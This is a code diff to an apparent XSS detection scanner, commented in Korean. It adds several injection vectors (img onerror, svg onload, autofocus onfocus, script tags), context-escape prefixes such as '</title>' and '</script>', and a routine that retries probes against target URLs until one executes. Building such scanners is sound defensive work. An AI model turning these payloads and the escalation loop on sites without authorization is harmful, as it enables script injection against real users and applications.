@@ -47,17 +47,53 @@ class OracleResult:
         return self.executed or self.parsed
 
 
-def make_probe() -> XssProbe:
-    """고유 마커·태그·실행프로브가 담긴 프로브 1개 생성."""
+def _exec_vectors(tag: str, prop: str) -> str:
+    """고유 태그(파싱 관측용) + 여러 실행 벡터(모두 같은 window 마커 설정).
+
+    단일 벡터(img onerror)만 쓰면 그 싱크가 필터되면 실행형을 통째로 놓친다. 한 번의 주입에
+    서로 다른 실행 벡터를 함께 실어 **컨텍스트/필터 다양성에 대한 리콜**을 올린다(요청 수 불변):
+      - img/onerror, svg/onload, input autofocus/onfocus : DOM 삽입(innerHTML)에서 실행
+      - <script> : 서버가 응답 HTML 에 원문 반영(초기 로드 파싱)될 때 실행
+    어느 벡터든 실행되면 window.<prop>='HIT' → 오라클이 결정론 확정(0-FP 유지)."""
+    return (
+        f"<{tag}></{tag}>"
+        f"<img src=x onerror=\"window.{prop}='HIT'\">"
+        f"<svg onload=\"window.{prop}='HIT'\">"
+        f"<input autofocus onfocus=\"window.{prop}='HIT'\">"
+        f"<script>window.{prop}='HIT'</script>"
+    )
+
+
+def build_probe(prefix: str = "\"'>") -> XssProbe:
+    """컨텍스트 탈출 접두(prefix) + 다중 실행 벡터로 프로브 1개 생성.
+
+    prefix 는 반영 컨텍스트(따옴표 속성·태그 사이·<title>/<textarea>/<script> 내부 등)를
+    깨고 나오기 위한 것. 기본 `"'>`(텍스트/따옴표속성). 각 프로브는 고유 marker/tag/prop.
+    """
     marker = "xss" + uuid.uuid4().hex[:8]
     tag = "xp" + marker            # 예: xpxss1a2b3c4d
     exec_prop = "__" + marker      # 예: __xss1a2b3c4d
-    # 다양한 컨텍스트를 깨고 나오기 위한 접두( "'> ) + 고유 태그 + 실행 프로브(img onerror)
-    payload = (
-        f"\"'><{tag}></{tag}>"
-        f"<img src=x onerror=\"window.{exec_prop}='HIT'\">"
-    )
+    payload = prefix + _exec_vectors(tag, exec_prop)
     return XssProbe(marker=marker, tag=tag, exec_prop=exec_prop, payload=payload)
+
+
+def make_probe() -> XssProbe:
+    """고유 마커·태그·다중 실행벡터가 담긴 프로브 1개(기본 컨텍스트 탈출 `"'>`)."""
+    return build_probe("\"'>")
+
+
+# 컨텍스트 탈출 접두 배터리 — 기본 텍스트/속성부터 특수 컨텍스트 종료 태그까지.
+# 반영 지점이 <title>/<textarea>/<script>/<option> 안이면 그 컨텍스트를 먼저 닫아야 실행됨.
+_BATTERY_PREFIXES = ("\"'>", "</title>", "</textarea>", "</option>", "</script>")
+
+
+def make_probe_battery() -> list[XssProbe]:
+    """컨텍스트 다양성 배터리 — 접두별 프로브 목록(각자 다중 실행 벡터).
+
+    기본 프로브(`"'>`)가 반영은 되나(reflected_raw) 실행이 안 될 때, 반영 지점이 특수
+    컨텍스트(title/textarea/script/option) 안이라 탈출 접두가 달라야 하는 경우를 커버한다.
+    호출자는 drive_battery 로 '실행 나올 때까지' 순차 시도(증거 기반 escalation 권장)."""
+    return [build_probe(p) for p in _BATTERY_PREFIXES]
 
 
 def observe(driver, probe: XssProbe, span: int = 80) -> OracleResult:
@@ -164,6 +200,39 @@ def observe_urls(driver, probe: XssProbe, urls, settle: float = 0.6,
     if last is not None:
         return None, last[1]
     return None, OracleResult(executed=False, parsed_count=0, reflected_raw=False, excerpt="")
+
+
+def drive_battery(driver, build_url, probes, settle: float = 0.6,
+                  spa_settle: float = 2.0, spa_polls: int = 4):
+    """프로브 배터리를 순차 구동해 '실행'을 유도 — 증거 기반 escalation(요청 낭비 차단).
+
+    build_url(probe)->url 로 각 프로브의 주입 URL 을 만들고 drive_and_observe 로 관찰한다.
+    - 실행(executed) 즉시 확정 반환.
+    - 첫 프로브가 **반영도 안 되면**(reflected_raw·파싱·실행 전무) 입력이 출력에 안 닿는 것
+      → 다른 컨텍스트 접두도 소용없으니 중단(비용 절약).
+    - 반영은 되나 실행이 안 되면(컨텍스트 탈출 실패 의심) 나머지 접두로 계속 시도.
+    반환: (OracleResult, XssProbe|None) — 실행>파싱>마지막관찰 순.
+    """
+    best = None
+    last = None
+    probes = list(probes) or [None]
+    for i, probe in enumerate(probes):
+        if probe is None:
+            break
+        res = drive_and_observe(driver, build_url(probe), probe, settle, spa_settle, spa_polls)
+        last = (res, probe)
+        if res.executed:
+            return res, probe
+        if res.parsed and best is None:
+            best = (res, probe)
+        # escalation 게이트: 첫 프로브가 반영 흔적조차 없으면 더 볼 것 없음
+        if i == 0 and not res.reflected_raw and not res.hit:
+            break
+    if best is not None:
+        return best
+    if last is not None:
+        return last
+    return OracleResult(executed=False, parsed_count=0, reflected_raw=False, excerpt=""), None
 
 
 def _excerpt(src: str, marker: str, span: int = 80) -> str:
